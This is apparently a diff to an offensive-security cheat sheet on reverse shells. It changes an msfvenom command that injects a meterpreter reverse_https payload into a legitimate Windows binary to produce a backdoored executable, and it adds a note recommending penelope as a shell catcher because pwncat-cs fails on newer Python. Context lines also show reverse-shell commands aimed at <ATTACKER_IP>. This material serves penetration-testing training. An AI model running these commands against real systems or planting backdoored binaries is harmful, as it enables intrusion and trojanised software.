@@ -153,7 +153,7 @@ msfvenom -p windows/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 --nopsled 1
 ```bash
 # Inject payload into legitimate signed binary, keep original functionality
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<ATTACKER_IP> LPORT=443 \
-  -x /usr/share/windows-resources/binaries/putty.exe -k \
+  -x /usr/share/windows-resources/binaries/plink.exe -k \
   -f exe -o putty_backdoored.exe
 
 # -x : template binary
@@ -818,6 +818,8 @@ Invoke-ConPtyShell <ATTACKER_IP> 4444 -Rows 50 -Cols 200
 ---
 
 ## Phase 4: Catching Shells with pwncat-cs
+
+> **Note:** pwncat-cs 0.5.4 crashes on Python 3.13+ (`No module named 'distutils'`), so it does not run on current Kali. Use `penelope 4444` (packaged): it upgrades the TTY by itself and handles several sessions.
 
 `pwncat-cs` is the modern Python rewrite of pwncat (Caleb Stewart fork). Provides automatic TTY upgrade, persistence, privesc enumeration, and tab completion in caught shells.
 
